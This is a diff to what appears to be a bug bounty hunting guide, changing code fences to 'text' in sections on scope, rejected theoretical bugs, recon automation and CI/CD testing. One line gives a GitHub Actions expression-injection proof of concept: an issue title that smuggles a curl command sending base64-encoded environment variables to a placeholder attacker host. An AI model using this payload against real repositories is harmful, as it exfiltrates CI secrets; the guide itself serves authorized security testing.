@@ -38,7 +38,7 @@ lists.
 One out-of-scope request = potential ban. One out-of-scope report = instant
 close.
 
-```
+```text
 Read: every in-scope domain
 Read: every out-of-scope exclusion
 Read: excluded bug classes ("we do not pay for X")
@@ -52,7 +52,7 @@ Read: safe harbor clause
 
 Theoretical bugs waste your time AND damage your validity ratio when submitted.
 
-```
+```text
 NOT a bug: "Could theoretically allow..."
 NOT a bug: "Wrong but no practical impact"
 NOT a bug: "3+ preconditions all simultaneously required"
@@ -90,7 +90,7 @@ Kill signals:
 Use automation for RECON only (subdomain enum, live hosts, URL crawl).
 Manual testing finds unique bugs. Automated scanners find duplicates.
 
-```
+```text
 Automation: recon (subfinder, httpx, katana, nuclei)
 Manual: IDOR testing, auth bypass, business logic, race conditions
 ```
@@ -113,7 +113,7 @@ smuggling, CI/CD
 
 One target deeply understood > ten targets shallowly tested.
 
-```
+```text
 Read 5+ disclosed reports for the target before hunting
 Understand the business domain
 Map the crown jewels (what would hurt the company most?)
@@ -204,7 +204,7 @@ find . -name "*.yml" -path "*/.github/workflows/*" | xargs grep -l "pull_request
 
 **Expression injection PoC (create an issue with this title):**
 
-```
+```text
 test"; curl https://ATTACKER.com/$(env | base64 -w0) #
 ```
 
